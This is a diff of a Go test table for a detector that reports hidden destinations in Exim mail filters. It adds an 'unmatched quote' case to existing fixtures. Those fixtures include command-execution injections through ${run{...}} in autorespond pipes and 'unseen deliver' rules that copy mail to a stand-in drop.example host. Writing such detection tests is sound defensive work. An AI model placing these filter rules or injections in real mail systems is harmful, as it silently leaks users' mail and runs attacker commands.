@@ -53,6 +53,7 @@ func TestEximFilterHiddenDestinationsAreReported(t *testing.T) {
 		"trusted header":   {`pipe "/usr/local/cpanel/bin/autorespond $h_x-to:"`, pipe},
 		"trusted escape":   {`pipe "/usr/local/cpanel/bin/autorespond \"\\x24{run{/home/u/x.sh}}\""`, pipe},
 		"trusted literal":  {`pipe "/usr/local/cpanel/bin/autorespond \"\\N\\x24{run{/home/u/x.sh}}\""`, pipe},
+		"unmatched quote":  {`unseen deliver "b\"@drop.example (@example.com"`, exfil},
 		"own local part":   {`unseen deliver "$local_part@drop.example"`, exfil},
 		"own domain part":  {`unseen deliver "$local_part@$domain.drop.example"`, exfil},
 		"local as domain":  {`unseen deliver "evil@$local_part"`, exfil},
